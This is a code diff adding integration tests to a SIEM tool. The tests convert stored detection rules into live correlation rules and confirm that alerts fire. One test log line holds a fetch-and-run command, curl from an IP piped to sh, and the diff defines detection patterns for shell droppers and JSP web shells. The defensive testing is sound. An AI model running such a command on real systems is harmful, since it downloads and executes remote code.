@@ -28,6 +28,7 @@ import { dirname, join } from "node:path";
 import { fileURLToPath } from "node:url";
 import { requireLiveDb } from "./_require-live-db";
 import { suggestParserFromSamples } from "../shared/parserSuggest";
+import { draftFromDetectionRule } from "../shared/ruleDraft";
 
 process.env.INGEST_QUEUE_MODE = "off";
 
@@ -61,6 +62,20 @@ const ACME = (n: number, user: string, act: string, ip = "198.51.100.77") =>
   // Linear patterns only: no nested unbounded quantifiers in anything it proposes.
   const all = [...kv.fieldRules, ...js.fieldRules, ...tx.fieldRules].map((r) => r.regex);
   ok(all.every((r) => !/\)[*+]|\][*+][^)]*\)[*+]/.test(r.replace(/\\./g, ""))), "every proposed pattern is free of nested unbounded repetition");
+}
+
+// ── 1b. A Detection Rules row as a draft for the live editor ────────────────
+console.log("\n=== 1b. a Detection Rules draft becomes the live editor's fields ===");
+{
+  const d = draftFromDetectionRule({ name: "[Sample] Web Shell Upload", description: "x", severity: "HIGH", matchPattern: "(?i)cmd\\.jsp", timeWindow: 600, threshold: { count: 3 },
+    mitreAttackIds: ["T1505.003"], dataSource: ["web"], ruleLogic: { conditions: [{ field: "message", operator: "contains", value: "" }, { field: "category", operator: "equals", value: "web" }] } });
+  ok(d.name === "Web Shell Upload" && d.severity === "high" && d.mitreAttackIds === "T1505.003", `name loses its [Sample] tag; severity and MITRE ids carry over  [${d.name}/${d.severity}/${d.mitreAttackIds}]`);
+  ok(JSON.stringify(d.conditions) === JSON.stringify([{ field: "category", operator: "equals", value: "web" }, { field: "message", operator: "regex", value: "(?i)cmd\\.jsp" }]),
+    `the blank starter is dropped and the match pattern becomes a message regex  [${JSON.stringify(d.conditions)}]`);
+  ok(d.timeWindow === 10 && d.threshold === 3, `seconds become minutes; the threshold count carries over  [${d.timeWindow} min / ${d.threshold}]`);
+  ok(d.notes.some((n) => /Data source tags \(web\)/.test(n)) && d.notes.some((n) => /group by/.test(n)), "what has no place in the live editor is said in the notes");
+  const empty = draftFromDetectionRule({ name: "blank", ruleLogic: { conditions: [{ field: "message", operator: "contains", value: "" }] } });
+  ok(empty.conditions.length === 0 && empty.notes.some((n) => /no usable conditions/.test(n)) && empty.timeWindow === 5 && empty.threshold === 1, "a draft with nothing usable says so and gets the editor's defaults");
 }
 
 // ── 2. What the pages send, statically ──────────────────────────────────────
@@ -290,6 +305,38 @@ try {
       const del = await ui("DELETE", `/api/custom-parsers/${id}`);
       ok(del.status === 200 || del.status === 204, `delete  [${del.status}]`);
     } else ok(false, "the save returned the new parser's id");
+  }
+
+  // ── 7. Detection Rules page: a draft, opened in the rule builder, is a live rule ──
+  console.log("\n=== 7. a Detection Rules draft, used in the rule builder, detects ===");
+  {
+    // What the Detection Rules page stores for a draft with a match pattern.
+    const dr = await ui("POST", "/api/detection-rules", { name: `[Sample] Shell dropper ${S}`, description: "curl piped to a shell", category: "intrusion", severity: "high", ruleType: "signature",
+      dataSource: [], matchPattern: "curl[^\\n]{0,200}\\|\\s*(?:ba)?sh\\b", timeWindow: 300, threshold: { count: 1 }, mitreAttackIds: ["T1059.004"], isEnabled: true, confidence: "80", autoCreateOffense: true,
+      ruleLogic: { conditions: [{ field: "message", operator: "contains", value: "" }] } });
+    ok(dr.status === 201, `the draft is stored  [${dr.status} ${dr.status === 201 ? "" : dr.text.slice(0, 140)}]`);
+    const line = `<86>Jul  2 10:00:00 web-01 sudo:   deploy : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/bin/sh -c curl -s http://198.51.100.77/i.sh | sh #${S}`;
+    await ingest({ message: line.replace(`#${S}`, `#${S}-before`) });
+    await sleep(3000);
+    ok(Number((await pool.query(`SELECT count(*)::int n FROM alerts WHERE tenant_id=$1 AND title ILIKE $2`, [tenantId, `%Shell dropper ${S}%`])).rows[0].n) === 0, "as a Detection Rules row it raises nothing — no engine reads that table");
+    // "Use in rule builder": the draft, then the editor's own save.
+    const d = draftFromDetectionRule(dr.json);
+    const body = uiRule(d.name, d.conditions, { timeWindow: d.timeWindow, threshold: d.threshold });
+    const saved = await ui("POST", "/api/siem/correlation-rules", { ...body, description: d.description, severity: d.severity, mitreAttackIds: d.mitreAttackIds.split(",").map((x) => x.trim()).filter(Boolean) });
+    ok(saved.status === 201, `opened in the rule builder and saved, it is a rule the engine accepts  [${saved.status} ${saved.status === 201 ? "" : saved.text.slice(0, 160)}]`);
+    await pipeline.refreshRulesIfChanged();
+    await ingest({ message: line });
+    ok((await waitAlert(saved.json?.id)) >= 1, "…and the next matching log raises its alert");
+    // Every seeded sample converts into something the live editor can save.
+    const { DEFAULT_DETECTION_RULES } = await import("../server/routes");
+    let accepted = 0;
+    for (const r of DEFAULT_DETECTION_RULES) {
+      const sd = draftFromDetectionRule(r);
+      const res = await ui("POST", "/api/siem/correlation-rules", { ...uiRule(`${sd.name} ${S}`, sd.conditions, { timeWindow: sd.timeWindow, threshold: sd.threshold }), severity: sd.severity });
+      if (res.status === 201) accepted++; else console.log(`    … ${r.name}: ${res.status} ${res.text.slice(0, 160)}`);
+    }
+    ok(DEFAULT_DETECTION_RULES.length === 6 && accepted === 6, `all six seeded samples open as rules the editor can save  [${accepted}/${DEFAULT_DETECTION_RULES.length}]`);
+    await pool.query(`DELETE FROM detection_rules WHERE tenant_id=$1`, [tenantId]).catch(() => {});
   }
 } catch (err: any) {
   ok(false, `the run completed without throwing  [${err?.stack ?? err}]`);
